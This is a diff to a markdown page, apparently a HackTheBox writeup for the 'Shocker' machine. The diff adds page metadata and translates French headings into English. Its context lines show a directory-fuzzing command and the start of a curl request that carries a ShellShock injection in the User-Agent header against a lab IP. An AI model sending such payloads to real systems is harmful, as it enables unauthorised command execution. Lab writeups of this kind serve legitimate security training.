@@ -1,9 +1,27 @@
 ---
+description: >-
+  Shocker HackTheBox Easy Linux machine writeup covering ShellShock Attack (User-Agent) and abusing Sudoers Privilege (Perl), with practical commands, foothold analysis, and privilege escalation notes.
 icon: linux
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
-
-# Shocker HackTheBox (compte-rendu)
-
+# Shocker HackTheBox Writeup
 {% embed url="https://app.hackthebox.com/machines/Shocker" %}
 
 {% hint style="warning" %}
@@ -69,7 +87,7 @@ wfuzz -c -t 200 --hc=404 -w /usr/share/SecLists/Discovery/Web-Content/directory-
 
 Cela nous révèle le répertoire **cgi-bin**, souvent associé à des scripts exploitables.
 
-## Vulnérabilité ShellShock
+## Vulnerability ShellShock
 
 #### Recherche de fichiers exploitables
 
@@ -135,7 +153,7 @@ curl -s -X GET "http://10.10.10.56/cgi-bin/user.sh" -H "User-Agent: () { :; }; e
 
 <figure><img src="../../../.gitbook/assets/image (927).png" alt="" width="563"><figcaption></figcaption></figure>
 
-## Élévation de Privilèges
+## Privilege Escalation
 
 ### Sudoers - Perl
 
